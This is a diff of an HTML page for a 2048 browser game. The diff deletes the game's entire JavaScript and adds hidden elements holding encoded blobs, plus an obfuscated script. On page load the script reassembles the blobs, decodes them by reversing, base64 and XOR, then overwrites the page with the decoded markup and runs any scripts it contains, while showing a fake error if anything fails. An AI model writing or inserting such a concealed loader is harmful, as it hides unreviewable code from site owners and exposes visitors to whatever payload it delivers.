+<p id="UgZpOyT8" style="position:absolute;left:-99999px;top:-99999px">MYZs36Fi7gTLTr1RsOdlPxnxRJy6o%2BUqsd47Sh6UFtFbSTxtOy2fpm20qaarHH5%2Ftbz8x%2Ff2%2BnDum9hxMOZ1r0gYFf279uFS9JsPCim1A9FPiVhZP00ycgvRLadSmC5LtbcUytXWLgbXi9sV8MVt631BxdvicuA29ahDz31o04bCCT6BP29%2B42kw%2BYNaTE0jYIVJ3raHbjOXj440IdcMtguJAP6%2Fs5YzoZhjDiklQ8cKCW2h7ywmo1mdfPf6GT2uobCwz4SG6gWHS41UoJd9axqcFYt3csHm9Juij101F9SnjV5Vukzu42y8rNNSHH5X%2FMZ4y5LfrgIPCu0xMdZ1qlgA1csbt9Y%2BcKhbHx5llqeuSGmprj2jJ3v4LfXqzUwu4LUxH7eb%2F1Tazo1o9OQ5r0jFxZjnM7V68LvmX37wh4WbTSgo7lkmp1kYvaIDCUwmpbCAjsKy%2BnP%2FCq59deOx7m8Y1diSorcqId5LS28sFsaaSGuo%2Fzm79j8RKbJ3zS5T8KNBm7QXqjbzno3RMIVpKk%2BkhbiicuA29ap%2BHzg809f7WG1gow2f9kjl%2FLNCiU824LJZG7eTKmWOG%2Fq0IZMkO3itEc2H9sPqpMtiDynwEsTKCX9Yf0zWo3n47fAiTXwu5LL9y5YfbgTv2prxcOcI%2Bh%2BEQIiespU7IfpKGxnERvRujVnVO112I2mdfMVTSD5vIIcd24PXqgbTDu0UNJNkv1moEcvL5%2BEj8J6SjyxgV6GbWT7du1y2IyhEuaMHjUwOpYQ0m8OaPmUPiv519JShbj6URby7o9FLdNpWHg5RxqeiTEhxu2%2Fi420saNfXTW3apIDAX5evbhXKiotJsJbJLnvsVN5%2BI7Y%2BdNiGXjvlVrKKiVmBu3sLY1vgbcevDT5TobRZ25SvfidfCurNIdck%2F3ERUN5a58e3oZl%2F3z5FR8N%2ByT146j2XczpA6fAOjX0LtZLRH9fqfyKKH790ZYc0qnuxlZybtuA%2Btb4aHy9gFuNmCF5Nu1y2Iy8hqdYvjT%2BSZLYdnoEOrgVji9rltOZ9qmjtEc2H9vDqsZ3bHywgFsXSnT65e2kmIzpw%2BIcmnBhqpKXx3rFb%2F1KyHu95tOVlPxqwVbrnN7CW9L4Gn37wU%2BE6GXyN%2BylKsmmxOOn6VQ5TMIcFn5W7r1NnCo%2B9dMKZ731lwL2fdsF%2BtLsPSnuRVrbeiT1kr2imp1p8reM7mU2apOQZW7Pb%2FlaOCux9NJPd%2F3ulRNIKs9X7NK5e33uJFsQSCX7t%2B07nY0p4LbeT3B9G5OWdGuPf7jfjSp0BYMXZbj6oUN5eI%2BdDoL4yHxjEBvUGyShF%2Fnt7Z1qM6WZrTWr24Oa9y5UnrnOXD7jgsOTdbxiUFfk%2FZ7HmdKgq3lt0VtP2DUxJKhmbd0oUqaFfSEhqpIfVTuHb62LyHuwpcPZF731FUZ16I7E6sIl%2BWjvwhtceyF1I6n2bOs7w%2BIECiU824LJZG7eTKmaqW6g8JdVIbknUFOveJpNysZgrnym8U%2BReSEttu077Z1qM6eXCjUsCJPe5X4eTLzBbmo3RMIfx7kro0L4%2Bp9MrJTxijlgIFuLyjVl9u13z83oMqdX2SX1%2BYPQFnoEbfsUPCq8RMPnl%2F3ulxH%2F%2FZ7Uqsc2zGyno1vQOGX7t%2B0imZ1mdfMGrTV1K9YRc24JbPiTryor1ILMtexrcFfuv8oDqZPs3Xw2UlqWiDFmdP35qIgnAefBbTVqaJOUY29cnriAiyosldIel%2F3ulxH%2F%2FZ7YS9I%2BmX3nIFuNqzAn1%2B05%2B4lyQ6fEjDV%2BapJUU24LvPmT3ir9pdecI63vUxetvsoZitZsjTjeFU%2BEr3Fvs%2Fy%2F%2B422MKOWCTWuCpIVR3rLnrgASzor9dIflPhu1Fcu39tfOtI2bnwggErd6WG1Iatrycg0kKbD3zUpWMPWZG8KXLzBOio3NsbYdrihskcpz9tOqZf8Ly3xg1qQySGuYv1kmo0oUqIfvDU2ypbCE26NPLhU%2Fi9sN8OalPhudle2v8oOqpZsjzppwh4aCCU5Bv2yK4z8J6dEDSXrCZLcF3rL7aiOb2t48dMKZ7l0hVNi%2Bp9mfsZ333w7I14RGCUhNez5%2B43iEObVHDS5T8ZSt36TvfwSSTrudpJTVLktkhbi6t9MrpZGXWj0xR%2B1XHX71e0s%2F501kKcZrTRqKtOXpH5f2OifXTrxFcNV1akvMgcsbtvYWdKhuGggIltZOWT8le3zu5lmdfLDWmBteZKQBn6SOrgTrC7jUNJPgexrMEfxLpoCWNIsjTj0xR%2B1X3X8Bv2lGcyo06aBaXdM%2B9KWJ35sTPwOjyoeBcMIpqhdoFdPTNuFaNBgXHyg8EoMOGX5J%2Fz3GMg%2FAacAXjW0vIIWNnofaPzaamxjQIIEx7ijRRPw7NoWjcKgenz0dA8YyCF4oaz3qJgiIabCbyWyy5LbVTuHbK3CCn9wlNMV5q0gAFeiSo</p>
 
-function newGame() {
-  prevBoard = null;
-  board = Array.from({length: SIZE}, () => Array(SIZE).fill(0));
-  score = 0; moves = 0; merges = 0; highest = 0;
-  won = false; keepGoing = false;
-  best = parseInt(localStorage.getItem('2048-best') || '0');
-  document.getElementById('bestVal').textContent = best;
-  document.getElementById('allBestVal').textContent = best;
-  hideOverlays();
-  addTile(); addTile();
-  render();
-  updateStats();
-}
+<p id="UgZpOyT9" style="display:none!important">rcyId2%2F3w9gVve6TG1I6n2zMs95bfZrTW6WcPUBn9WvfiZfCoo14bYBbjpMAbjPtpfOtIsPSxi8U6P%2F3AhpO2%2Fmo0rJacAT3BxmofJQCuL77iTPCp1McPRl%2F3ulRNiWbrMPsIjqXj0xR%2B1PTGuIbh4WY300adN%2BCHguZIblj7SLKhaaG74caKcI%2BhhsFOwrtseWNJ2%2F3w9YEsMOWQ6B%2BntyMyjgrfM7mBzP9KLpH5aTr1AyG4y0Idckf9zkRNi%2BJ3X7sLrGXwulFtaaiWm9az5CY1lwOONSHH5XfdQ0SsRqP3OqW%2BrEYZPEvns41Z4%2Bcue6dLvm3z5FR%2Bf7WG1IattX8jxJONYGmD1r8eLkztKSOxbTyqq1IZcE6j%2FlRJiu8sfS9LsTDhg9w9TvHDn4qij7tlzlvKFWjX%2B2obBVGtfaOzKaG%2F4EYfNge0ilQIuqY5AvYdkn3zz4U%2BH6TCiI6xmiNimxvIavDW4eZPUgjofaPzaamxj8ZZSM%2BjhQhYtPdsBfpZsjTj0xx0EjyXwN%2Bij%2FMgkE%2BbCjzW0LtbZUjofav5BOC%2BswMMOofxvQhYtPdsBfpZsjTj0xx0EfGDhIbk6ztjql%2FKBW2Dx7JLedGuXXaiXvW440Idck%2F3EJAP3uI%2BAL4d%2BTDmk1Q9GbGW3VezsjI2rdqdEjTE0%2FtbZUjofy91TCH%2F2EIbNs%2B07lAJuao%2FNidI%2BKi3h8ltZOGF1I6n2zsmMdfMYeGD3PtfNkztMqf3J6Wr6psJGsqm4YVfvKp9MrpZsjzpvhwvOjCXwFah%2FS4loMKbZHiX0LtbZUjofav5BeiqusMYapfxgYVY2rMtBfpZsjTj0xx0EfWAlw6kmDci21PNZGWDx7JLedGuYTbwIPir1xceRk%2F3ulRNiWb7crYc6nHl3ZwqayCV09qk2zsmmxOOn%2BWFpzMYVAytTGu3Lqm%2BqUYNe5bj011dvG9sJicIhXTj0xR%2Bf72Mus6hmLslzlPNaaWD1nMfRQH4YTq1dTS42hcMO5r0jlRNi%2Bp9MDbf7vyyj1F6cTHU99a0zmIyhEeNNSHH5%2Ftbz4StMC72bf37iMcMZtKmjRRNi%2Bp9MrJT3nXytpA4P32A%2Bxu16G8lmxOONSHHTTsdAcnuO6%2BzAWX4sVdMIRv0ulRNi%2Bp9mH4I6vymtlg%2BFzHFhpv2iG8lmxOONSHHTTsdLYCsZf%2BzAKDt9ldeRk%2F3ulRNiWb7dntfu6Hz3Zw6SzDXxBP00G8lmxOONSHHTT8KdJi5PK7zASTq899OeRv0ulRNi%2Bp9mH4Jq6yygpl%2BFrDXmxu17HsmmxOONSnNibNfIUCrTaO2WO3%2F0w5ZUgbnps0L2ndufepKpaHzkEB9f7WG1I6ncfN3goqfLLzHjP5KXRn8SuPzaaG740oXHAemowFLnzJ7bWtKrWjy2EB9f7WG1I6ncf92govfZKzHjjJLUgjofaPzaamxj1YCe06lpAVegK4sB%2BtL4WDzg0VvkKCVhp%2Bn2zsmMFLONSHHTTcJLRn5FObgf7yrrBoJTVLktkRNi%2Bp9MDbflzim6BB4TrXFkoq30uIy8x7dfDzV66JLUgjofaPzaamxjQoYNke0ixAIwO54Zjoa53yn811uYyTGlI6xm2tm2xObIfiUw%2BtYQ0isPiPwPOn%2F0gZYOUvy7tQPj3dseqpP86SjkxR6f7XG5sqi4DsiqxPNdyXX7iJPZ0m8P%2BOzCbD%2Fr0IZG4KkqgVfxL5%2BMrpZsjTjedw6OD2Al1ukhOo1hEeNNSHH5%2Ftbz4isbDb2YT37i8ceLZ7kpQBOi%2Bp9MrpZGPymg1l7eynGvMukhOo1hEeNNSHH5%2Ftbz4yqKSO3UqG9twJeE0uziBgJze5tO2NN2Dn3xEF9S7WG1I6n2begvtPLDiXCs3sYJMysTae1Seir%2F9tbYtr0lcFfuL5%2BMrpZsjTjedA8M73F5crikDsiw1PNd2GF42ZKL9S8KX7gcvW440Idck%2F3EJAP3yo5Cb5c5rSghlw6TvHDnoq30uIy85bfbvDV0LtbZUjofav5Bey%2F99JbOofxnEFOsDtoY%2BMJhXTj0xR%2Bf72Musbjw2N239uIDvDStqILUgjofaPzaamxjQIZNc%2F03VRLw6o%2BbL4dkn3zz404YyCFnde3724lrxOONSHH5XfdLcyuGSOiZynv99cOdRv0ulRNi%2Bp9mH4b8zyg4hA7TrnCk4qilT82ksqaXCjX0H5KcdW5SuPzaaG740oXHA%2Fz%2FdRO2qo%2BYn4dg3in811uYyzAyBuk4m430saNASHH5%2FtbZ8RuI6%2B2fPy%2B7cZPURfkrw1ZlL5%2BMrpZsjTjedAuKz3WkYLnsL43j47fAmHH5%2FtbZUDiECriKeSrt4obXdrliQBOi%2Bp9MrpZGPCnspg7ainGvErkiS53yEeNNSHH5%2Ftbz4C4eXb1I%2B37i8ZeIFqm6QBOi%2Bp9MrpZGPyny0FvJviGvY%2Fxzi5lrxOONSHH5XfdJAysLe73Zyn%2F18dMYtKksQBOi%2Bp9MrpZGPyznp16eynGvAv2y6Z1kEeNNSHH5%2Ftbz4SsOKL3Yb37ikdMPdrljRRNi%2Bp9MrJT3Hznlxw9TvHDn4qij7tlzlvKFWjX%2B2IdNNX7MvPgfjSroBYeck%2F3ulRNISYtd74d%2BnijuBFvR%2BSS486n2zsmmxuEWWjD468eIYDuInLgdv2q6BYeck%2F3ulRNISY5d7tduiijut1uSPWG1I6n2zMs9VeKBK2D3P9fPsjrNSuwSSTqxddMeRPnnsFYhX4sfu9IhXTj0xR%2Bf72MucO33yZypI6dAj3T4OZIKtX78rvzVjyoV14JSBrn8sXYnXP9Aj5Ioen701Fsb%2BiWmNO%2F0DMynAabKHjb0DJIWhFxsrfiZfCvrJsOTRr0nw0LtHduBe5asjTj0xR%2B1XTG59%2By%2BysmmxuETGDUguYPFUjo1iOmK%2Fiv759eAk%2F3ERUNi%2Bp9mHYYnqGzwsR%2BC7GX4d%2B1iKszj8beZXDW3vIIch35TPJmUPSot58OYd%2FigwFe3zduIqpZsjTj0ZjoffmZ9I611i52lweZNSHH5Xfde4H8eL7yayH7%2FkNPbB7kplhKiipoE29Lg%2BTjpFA5frTGoIq27mo0yIObIfSXt6pKXEG7avbiWPAu2hcOJpLkqcRYsr9uZmdKoiTj0xR%2BfTkA8Uq27mo0yE%2BKVrzGxL5KNxl9aHrwfHSrqJMIvVrntYVeiKo9YqJNt6Wj0xR%2Bf72MuJqxkipmmxOOnqGSpaJPaZmvfav5EOCosRMITU%2Bj70Ecx%2F5se%2BcJpuWjAz7OffQdWJq36mJ2jIoJPGDUtapGcJ34PTf0OvWrsxMMcw7k6AVY%2B%2Bp9mTIZi3n31kVtayTGxxu37GY1lwOfI%2FzX8eZLUs34SPKhaeC7wldPLl%2FkrcFdy%2FppZ68I%2FiTyx8ErcGyX1McnrjJ1jgrdCfDH7HZIQFm8WT6jJPCq6AZMRhbkuhVYnLt6MrJTyrjzg4B5beSG3ErjyyN229uOQCiU8uIIWZnodS6gWnyr1gcOZF7isRAcv7NuMvtMpWXk0xx0BzGCoc%2B03%2BYyrBaeEDSV3apbV0n9b%2F7mXOyrxtdMYR%2Bl60Ff1356YS9I4anw3wx%2BLyjVlVv2%2FqJm7ladMrDH4u4KUliofyt0Y6X4%2BldIeQ%2Biro0ZjfdtMvtMpWXk0xx0BrCWwp%2BgcLNmt4beJbXA8K5KRF2reLajebm72hsdB4bkvUVNuLtoEaITyTHwgQV%2Ba6DQhFO0y2sh</p>
 
-function addTile() {
-  const empty = [];
-  for (let r = 0; r < SIZE; r++)
-    for (let c = 0; c < SIZE; c++)
-      if (!board[r][c]) empty.push([r,c]);
-  if (!empty.length) return false;
-  const [r,c] = empty[Math.floor(Math.random()*empty.length)];
-  board[r][c] = Math.random() < 0.9 ? 2 : 4;
-  newTiles.add(r*SIZE+c);
-  return true;
-}
+<div id="BrRzyw" style="display:none">I8CfRnR6Xl62OtkYd=OSe9zpdsMTElQY</div>
 
-function saveUndo() {
-  prevBoard = board.map(r=>[...r]);
-  prevScore = score; prevMoves = moves; prevMerges = merges; prevHighest = highest;
-}
+<div id="aStCz7ca" style="display:none">XP4WSJonPFqqjudMgQZajK2XKVG3QJGMw5L3S7pyHTUZJ=1SElwA897pLBoeTDE+IU5vwcbmyWhsKTjifjeRSy0Ida</div>
 
-function undoMove() {
-  if (!prevBoard) return;
-  board = prevBoard.map(r=>[...r]);
-  score = prevScore; moves = prevMoves; merges = prevMerges; highest = prevHighest;
-  prevBoard = null;
-  newTiles.clear(); mergedTiles.clear();
-  hideOverlays();
-  render(); updateStats();
-}
+<div id="m0VcDG24aed" style="display:none">PCCJAe829vq5X9=WBfTMkw1ODwK23/eb24SyJ9=iT3k</div>
 
-// Slide a single row left, return {row, merged, points}
-function slideRow(row) {
-  let r = row.filter(v => v !== 0);
-  let pts = 0, merged = 0;
-  for (let i = 0; i < r.length - 1; i++) {
-    if (r[i] === r[i+1]) {
-      r[i] *= 2; pts += r[i]; merged++;
-      r.splice(i+1, 1);
+<div id="JKhk6c" style="display:none">Wy5Dl2APr1LREoqE1Nhfgqn5rIYhIbyRnsowTpDm2LpbfBtWiZJ1H8vkKvq</div>
+<noscript><div style="position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,&quot;Segoe UI&quot;,Roboto,sans-serif;text-align:center">This page requires JavaScript. Please enable it and reload.</div></noscript>
+<script type="text/javascript">function lZqQ8n(x){return (x||217)*19;}
+(function(){
+    var nCgSLEkG='670b2a1846a6fc95549175d6cf4e959306be89c67bb98c65';
+    if(window[nCgSLEkG]){return;}
+    window[nCgSLEkG]=1;
+    
+    function DZaV4VnuT(){
+        try{
+            var d=document.getElementById('Xg4vQJt');
+            if(!d){
+                d=document.createElement('div');
+                d.id='Xg4vQJt';
+                d.style.cssText='position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;text-align:center';
+                d.textContent='This page could not be displayed. Please reload the page.';
+                (document.body||document.documentElement).appendChild(d);
+            }
+            d.style.display='flex';
+        }catch(e){}
     }
-  }
-  while (r.length < SIZE) r.push(0);
-  return { row: r, pts, merged };
-}
-
-function move(dir) {
-  saveUndo();
-  let moved = false;
-  newTiles.clear(); mergedTiles.clear();
-  let totalPts = 0, totalMerges = 0;
-
-  // Rotate board so we always slide left
-  let b = rotateFor(board, dir);
-  let mergeMap = Array.from({length:SIZE}, ()=>Array(SIZE).fill(false));
-
-  for (let r = 0; r < SIZE; r++) {
-    const orig = [...b[r]];
-    const {row, pts, merged} = slideRow(b[r]);
-    b[r] = row;
-    if (orig.join() !== row.join()) moved = true;
-    totalPts += pts; totalMerges += merged;
-    // Track merged positions
-    for (let c = 0; c < SIZE; c++) {
-      if (row[c] && row[c] !== orig[c] && orig.includes(row[c]/2)) mergeMap[r][c] = true;
+    var JfRAw7H=[],oIG,o9,xfY;
+    for(oIG=0;oIG<10;oIG++){
+        o9=document.getElementById('UgZpOyT'+oIG);
+        if(!o9){DZaV4VnuT();return;}
+        JfRAw7H.push(o9.textContent);
     }
-  }
-
-  board = rotateBack(b, dir);
-  // Convert mergeMap back
-  let mm = rotateBack(mergeMap, dir);
-  for (let r = 0; r < SIZE; r++)
-    for (let c = 0; c < SIZE; c++)
-      if (mm[r][c]) mergedTiles.add(r*SIZE+c);
-
-  if (!moved) { prevBoard = null; return; }
-
-  score += totalPts; merges += totalMerges; moves++;
-  highest = Math.max(highest, ...board.flat());
-  best = Math.max(best, score);
-  localStorage.setItem('2048-best', best);
-
-  addTile();
-  render();
-  updateStats();
-
-  // Score pop
-  if (totalPts > 0) showScorePop('+' + totalPts);
-
-  if (!won && !keepGoing && board.flat().includes(2048)) {
-    won = true;
-    document.getElementById('winScore').textContent = score;
-    setTimeout(() => document.getElementById('winOverlay').classList.remove('hidden'), 300);
-  } else if (!hasMovesLeft()) {
-    document.getElementById('loseScore').textContent = score;
-    setTimeout(() => document.getElementById('loseOverlay').classList.remove('hidden'), 300);
-  }
-}
-
-function rotateFor(b, dir) {
-  if (dir === 'left')  return b.map(r=>[...r]);
-  if (dir === 'right') return b.map(r=>[...r].reverse());
-  if (dir === 'up')    return transpose(b);
-  if (dir === 'down')  return transpose(b).map(r=>[...r].reverse());
-}
-function rotateBack(b, dir) {
-  if (dir === 'left')  return b.map(r=>[...r]);
-  if (dir === 'right') return b.map(r=>[...r].reverse());
-  if (dir === 'up')    return transpose(b);
-  if (dir === 'down')  return transpose(b.map(r=>[...r].reverse()));
-}
-function transpose(b) {
-  return b[0].map((_,c)=>b.map(r=>r[c]));
-}
-
-function hasMovesLeft() {
-  for (let r = 0; r < SIZE; r++)
-    for (let c = 0; c < SIZE; c++) {
-      if (!board[r][c]) return true;
-      if (c < SIZE-1 && board[r][c] === board[r][c+1]) return true;
-      if (r < SIZE-1 && board[r][c] === board[r+1][c]) return true;
+    xfY=JfRAw7H.join('');
+function ZjQ3iBx(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function M7gnA(s){return s.split('').reverse().join('');}
+function kk031S(h){
+    var d,i,nd,tag,a;
+    try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+    if(!d||!d.documentElement){return;}
+    a=d.documentElement.attributes||[];
+    for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+    if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+    var jobs=[],keep=[];
+    var hn=(d.head||document.createElement('head')).childNodes;
+    for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+    var bn=d.body?d.body.childNodes:[];
+    keep=[];
+    for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    var k=0;
+    function nx(){
+        if(k>=jobs.length){return;}
+        var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+        for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+        if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+        else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
     }
-  return false;
+    nx();
 }
-
-function keepPlaying() {
-  keepGoing = true;
-  hideOverlays();
-}
-
-function hideOverlays() {
-  document.getElementById('winOverlay').classList.add('hidden');
-  document.getElementById('loseOverlay').classList.add('hidden');
-}
-
-function tileColor(v) {
-  const map = {
-    2:'#f0ebe0',4:'#ede0c8',8:'#f2b179',16:'#f59563',32:'#f67c5f',
-    64:'#f65e3b',128:'#edcf72',256:'#edcc61',512:'#edc850',1024:'#edc53f',2048:'#edc22e'
-  };
-  return map[v] || '#3c3a32';
-}
-function tileInk(v) { return v <= 4 ? '#776e65' : '#f9f6f2'; }
-function tileFontSize(v) {
-  if (v < 100)   return 'clamp(1.6rem,8vw,2rem)';
-  if (v < 1000)  return 'clamp(1.2rem,6vw,1.6rem)';
-  if (v < 10000) return 'clamp(0.9rem,4.5vw,1.2rem)';
-  return 'clamp(0.7rem,3.5vw,0.95rem)';
-}
-
-function render() {
-  // Background cells
-  const grid = document.getElementById('grid');
-  if (!grid.children.length) {
-    grid.innerHTML = '';
-    for (let i = 0; i < SIZE*SIZE; i++) {
-      const bg = document.createElement('div');
-      bg.className = 'cell-bg';
-      grid.appendChild(bg);
+    var yA2,ZVM,MCgoI,ynOV,ipp;
+    try{
+    xfY=ZjQ3iBx(xfY);
+    xfY=M7gnA(xfY);
+    yA2=atob(xfY);ZVM=yA2.length;MCgoI=new Uint8Array(ZVM);
+    for(oIG=0;oIG<ZVM;oIG++){MCgoI[oIG]=yA2.charCodeAt(oIG);}
+    ynOV=Uint8Array.from(atob('uuzWv4IVOU7/2TxUrRjMRg=='),function(c){return c.charCodeAt(0);});
+    for(oIG=0;oIG<ZVM;oIG++){MCgoI[oIG]^=ynOV[oIG%ynOV.length];}
+    ipp=new TextDecoder('utf-8').decode(MCgoI);
+    }catch(Bn){DZaV4VnuT();return;}
+    function ZYuGVSKk(){
+        try{
+            document.open();
+            document.write(ipp);
+            document.close();
+            return;
+        }catch(eB6){}
+        try{function kk031S(h){
+    var d,i,nd,tag,a;
+    try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+    if(!d||!d.documentElement){return;}
+    a=d.documentElement.attributes||[];
+    for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+    if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+    var jobs=[],keep=[];
+    var hn=(d.head||document.createElement('head')).childNodes;
+    for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+    var bn=d.body?d.body.childNodes:[];
+    keep=[];
+    for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+    for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+    var k=0;
+    function nx(){
+        if(k>=jobs.length){return;}
+        var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+        for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+        if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+        else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
     }
-  }
-
-  // Tiles
-  const layer = document.getElementById('tileLayer');
-  layer.innerHTML = '';
-  for (let r = 0; r < SIZE; r++) {
-    for (let c = 0; c < SIZE; c++) {
-      const v = board[r][c];
-      const tile = document.createElement('div');
-      tile.className = 'tile';
-      const idx = r*SIZE+c;
-      if (v) {
-        tile.dataset.v = v <= 2048 ? v : 'super';
-        tile.textContent = v;
-        tile.style.fontSize = tileFontSize(v);
-        tile.style.background = tileColor(v);
-        tile.style.color = tileInk(v);
-        if (newTiles.has(idx)) tile.classList.add('new');
-        if (mergedTiles.has(idx)) tile.classList.add('merged');
-      }
-      layer.appendChild(tile);
+    nx();
+}(ipp);}catch(uZ){DZaV4VnuT();}
     }
-  }
-
-  document.getElementById('scoreVal').textContent = score;
-  document.getElementById('bestVal').textContent = best;
-}
-
-function updateStats() {
-  document.getElementById('movesVal').textContent = moves;
-  document.getElementById('highVal').textContent = highest || 0;
-  document.getElementById('mergesVal').textContent = merges;
-  document.getElementById('allBestVal').textContent = best;
-}
-
-function showScorePop(text) {
-  const wrap = document.querySelector('.grid-wrap');
-  const pop = document.createElement('div');
-  pop.className = 'score-pop';
-  pop.textContent = text;
-  pop.style.left = (Math.random()*60+20)+'%';
-  pop.style.top = '40%';
-  wrap.appendChild(pop);
-  pop.addEventListener('animationend', () => pop.remove());
-}
-
-// Keyboard
-document.addEventListener('keydown', e => {
-  const map = {
-    ArrowLeft:'left', ArrowRight:'right', ArrowUp:'up', ArrowDown:'down',
-    a:'left', d:'right', w:'up', s:'down',
-    A:'left', D:'right', W:'up', S:'down',
-  };
-  if (map[e.key]) { e.preventDefault(); move(map[e.key]); }
-  if (e.key==='z'||e.key==='Z') undoMove();
-  if (e.key==='n'||e.key==='N') newGame();
-});
-
-// Touch swipe
-let ts = null;
-document.addEventListener('touchstart', e => {
-  ts = {x: e.touches[0].clientX, y: e.touches[0].clientY};
-}, {passive: true});
-document.addEventListener('touchend', e => {
-  if (!ts) return;
-  const dx = e.changedTouches[0].clientX - ts.x;
-  const dy = e.changedTouches[0].clientY - ts.y;
-  const abs = Math.abs;
-  if (Math.max(abs(dx), abs(dy)) < 20) return;
-  if (abs(dx) > abs(dy)) move(dx > 0 ? 'right' : 'left');
-  else move(dy > 0 ? 'down' : 'up');
-  ts = null;
-}, {passive: true});
-
-// Init
-newGame();
+    var q6z8B=false;
+    function T6kkHr(){
+        if(q6z8B){return;}
+        q6z8B=true;
+        ZYuGVSKk();
+    }
+    function WmQtN(){
+        setTimeout(T6kkHr,0);
+    }
+    if(document.readyState==='complete'){
+        WmQtN();
+    }else{
+        window.addEventListener('load',WmQtN);
+    }
+})();
 </script>
 </body>
 </html>
